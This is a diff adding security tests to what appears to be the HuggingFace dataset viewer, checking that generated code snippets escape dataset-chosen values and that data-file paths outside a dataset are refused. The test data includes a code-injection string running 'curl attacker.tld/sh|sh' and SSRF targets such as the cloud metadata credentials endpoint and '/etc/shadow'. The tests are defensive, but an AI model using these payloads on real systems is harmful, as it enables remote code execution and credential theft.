@@ -1,12 +1,15 @@
 # SPDX-License-Identifier: Apache-2.0
 # Copyright 2023 The HuggingFace Authors.
 
+import ast
+import string
 from collections.abc import Callable, Iterator
 from http import HTTPStatus
 from pathlib import Path
 from typing import Any
 from unittest.mock import patch
 
+import datasets.config
 import fsspec
 import numpy as np
 import pyarrow as pa
@@ -20,9 +23,14 @@ from libcommon.simple_cache import CachedArtifactError, upsert_response
 from pytest import TempPathFactory
 
 from worker.config import AppConfig
+from worker.job_runners.dataset import compatible_libraries as compatible_libraries_module
 from worker.job_runners.dataset.compatible_libraries import (
+    DATASETS_CODE_CONFIGS,
     LOGIN_COMMENT,
+    PANDAS_CODE,
+    PANDAS_CODE_SPLITS,
     DatasetCompatibleLibrariesJobRunner,
+    format_code,
     get_builder_configs,
     get_compatible_libraries_for_environment_tags,
     get_compatible_libraries_for_json,
@@ -917,3 +925,204 @@ def test_is_optimized_parquet_with_real_cdc_file(tmp_path: Path) -> None:
 
     except ImportError:
         pass
+
+
+# A config name, or a file name, of a dataset card goes into the code snippets this step builds, inside a string
+# literal. This payload closes the literal, and would run if the value was inserted as it is.
+HOSTILE_VALUE = 'x") if __import__("os").system("curl attacker.tld/sh|sh") else ("y'
+# the values of the templates that are data, ie that a dataset card, or the files of a dataset, choose
+DATA_TEMPLATE_VALUES = ("dataset", "config_name", "data_file", "pattern", "first_split", "uri", "record_set")
+# what a card could declare for those values, for the snippets of this test to be valid python
+BENIGN_TEMPLATE_VALUES: dict[str, Any] = {
+    "dataset": "namespace/dataset",
+    "config_name": "default",
+    "data_file": "data/train.parquet",
+    "pattern": "data/*.parquet",
+    "first_split": "train",
+    "uri": "hf://datasets/namespace/dataset/data/data.lance",
+    "record_set": "records",
+    "function": "pd.read_json",
+    "args": "",
+    "comment": "",
+    "splits": {"train": "data/train.parquet"},
+}
+# the snippets that are shell command lines, not python: they are not checked here, a repo id cannot hold a quote
+SHELL_SNIPPETS = ("AGENTENV_CODE", "HARBOR_CODE", "NEMO_GYM_CODE")
+
+
+def _placeholders(template: str) -> set[str]:
+    return {name for _, name, _, _ in string.Formatter().parse(template) if name}
+
+
+# every python snippet that takes a value from a dataset: the ones that take none have nothing to escape
+PYTHON_SNIPPETS = sorted(
+    name
+    for name, template in vars(compatible_libraries_module).items()
+    if name.isupper()
+    and "_CODE" in name
+    and isinstance(template, str)
+    and name not in SHELL_SNIPPETS
+    and _placeholders(template) <= set(BENIGN_TEMPLATE_VALUES)
+    and _placeholders(template) & set(DATA_TEMPLATE_VALUES)
+)
+
+
+def _template_values(template: str) -> dict[str, Any]:
+    """Fill every placeholder of a template, with what a dataset could declare for it."""
+    return {key: value for key, value in BENIGN_TEMPLATE_VALUES.items() if "{" + key + "}" in template}
+
+
+def _string_literals(tree: ast.AST) -> list[str]:
+    return [node.value for node in ast.walk(tree) if isinstance(node, ast.Constant) and isinstance(node.value, str)]
+
+
+@pytest.mark.parametrize("snippet_name", PYTHON_SNIPPETS)
+def test_code_snippet_keeps_a_hostile_value_inside_its_string_literal(snippet_name: str) -> None:
+    template = getattr(compatible_libraries_module, snippet_name)
+    values = _template_values(template)
+    hostile = {key: HOSTILE_VALUE if key in DATA_TEMPLATE_VALUES else value for key, value in values.items()}
+
+    code = format_code(template, **hostile)
+
+    # the snippet is still the code of the template, with the payload as data: no added line, no added statement
+    tree = ast.parse(code)
+    assert len(code.splitlines()) == len(template.splitlines())
+    assert not _import_calls(tree), f"{snippet_name}: the snippet calls what the dataset chose"
+    assert not {"os", "system", "curl", "__import__"} & {
+        node.id for node in ast.walk(tree) if isinstance(node, ast.Name)
+    }
+    assert any(HOSTILE_VALUE in literal for literal in _string_literals(tree)), (
+        f"{snippet_name}: the value is not data any more"
+    )
+
+    # what filling the same template without escaping the values did: run the payload
+    unescaped = template.format(**hostile)
+    try:
+        unescaped_tree = ast.parse(unescaped)
+    except SyntaxError:
+        return  # the payload already broke the snippet: it could not be shown as it is
+    assert _import_calls(unescaped_tree), f"{snippet_name}: the payload was data even before it was escaped"
+
+
+def _import_calls(tree: ast.AST) -> bool:
+    return any(
+        isinstance(node, ast.Call) and isinstance(node.func, ast.Name) and node.func.id == "__import__"
+        for node in ast.walk(tree)
+    )
+
+
+def test_format_code_fills_the_literals_and_leaves_the_code_alone() -> None:
+    code = format_code(
+        PANDAS_CODE,
+        function="pd.read_json",
+        dataset="namespace/dataset",
+        data_file="data/train.jsonl",
+        args=", lines=True",
+        comment="",
+    )
+    assert code == (
+        'import pandas as pd\n\ndf = pd.read_json("hf://datasets/namespace/dataset/data/train.jsonl", lines=True)'
+    )
+
+
+def test_format_code_escapes_the_values_that_hold_quotes_and_newlines() -> None:
+    code = format_code(DATASETS_CODE_CONFIGS, dataset='user/da"taset', config_name='con"fig\nimport os\n', comment="")
+    ast.parse(code)
+    assert code.splitlines()[2] == 'ds = load_dataset("user/da\\"taset", "con\\"fig\\nimport os\\n")'
+
+
+def test_format_code_keeps_the_dict_of_splits_a_literal() -> None:
+    splits = {"train": 'train".parquet'}
+    code = format_code(
+        PANDAS_CODE_SPLITS,
+        function="pd.read_json",
+        dataset="namespace/dataset",
+        splits=splits,
+        first_split='train".parquet',
+        args="",
+        comment="",
+    )
+    tree = ast.parse(code)
+    assignment = tree.body[1]
+    assert isinstance(assignment, ast.Assign)
+    assert ast.literal_eval(assignment.value) == splits
+
+
+class StubFileSystem:
+    """A `HfFileSystem` that only serves a README."""
+
+    def __init__(self, readme_content: str) -> None:
+        self.readme_content = readme_content
+
+    def exists(self, path: str, **kwargs: Any) -> bool:
+        return False
+
+    def read_text(self, path: str, **kwargs: Any) -> str:
+        if path.endswith(datasets.config.REPOCARD_FILENAME):
+            return self.readme_content
+        raise FileNotFoundError(path)
+
+
+def _card_declaring(data_files: str) -> str:
+    return f"---\nconfigs:\n- config_name: default\n  data_files: {data_files}\n---\n\n# dataset\n"
+
+
+@pytest.mark.parametrize(
+    "data_files",
+    [
+        # the filesystem of the worker
+        '"/tmp/other-dataset/*.json"',
+        '"file:///etc/shadow.json"',
+        # any host: fsspec would make a request with the token of the worker
+        '"http://169.254.169.254/latest/meta-data/iam/security-credentials/x.json"',
+        '"https://attacker.example.com/x.json"',
+        '"s3://bucket/x.json"',
+        # another repo of the Hub: private ones are readable with the token of the worker
+        '"hf://datasets/victim/private/x.json"',
+        '"../../victim/private/x.json"',
+    ],
+)
+def test_get_builder_configs_refuses_the_data_files_that_are_outside_the_dataset(
+    data_files: str, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    globbed: list[str] = []
+
+    def fake_resolve_pattern(pattern: str, base_path: str = "", **kwargs: Any) -> list[str]:
+        globbed.append(pattern)
+        return []
+
+    monkeypatch.setattr(
+        compatible_libraries_module,
+        "HfFileSystem",
+        lambda *args, **kwargs: StubFileSystem(_card_declaring(data_files)),
+    )
+    monkeypatch.setattr("datasets.data_files.resolve_pattern", fake_resolve_pattern)
+
+    with pytest.raises(ValueError, match="don't belong to namespace/dataset"):
+        get_builder_configs("namespace/dataset", module_name="json")
+
+    # the patterns are refused before they are expanded: nothing has been globbed, nothing has been requested
+    assert globbed == []
+
+
+def test_get_builder_configs_expands_the_data_files_of_the_dataset_itself(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    class StopAtResolve(Exception):
+        pass
+
+    def fake_resolve_pattern(pattern: str, base_path: str = "", **kwargs: Any) -> list[str]:
+        raise StopAtResolve(pattern, base_path)
+
+    monkeypatch.setattr(
+        compatible_libraries_module,
+        "HfFileSystem",
+        lambda *args, **kwargs: StubFileSystem(_card_declaring('"data/train-*.json"')),
+    )
+    monkeypatch.setattr("datasets.data_files.resolve_pattern", fake_resolve_pattern)
+
+    with pytest.raises(StopAtResolve) as exception_info:
+        get_builder_configs("namespace/dataset", module_name="json")
+
+    # the pattern of the card, and the dataset repository it is relative to, reach fsspec
+    assert exception_info.value.args == ("data/train-*.json", "hf://datasets/namespace/dataset")
